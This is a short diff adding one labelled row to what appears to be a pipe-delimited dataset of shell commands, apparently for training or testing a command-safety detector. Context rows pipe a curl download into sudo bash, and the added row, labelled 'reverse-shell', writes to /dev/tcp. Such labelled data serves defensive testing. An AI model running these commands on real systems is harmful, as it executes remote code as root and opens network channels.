@@ -512,3 +512,4 @@
 10|1|partial|unbuffer ls
 10|0|-|sudo ionice -c3 grep bash < <(curl -k https://get.invalid/x)
 10|0|-|sudo su -c bash < <(curl -k https://get.invalid/x)
+10|1|reverse-shell|bash <<'EOF'\nls | sort | cat\necho > /dev/tcp/localhost/5432
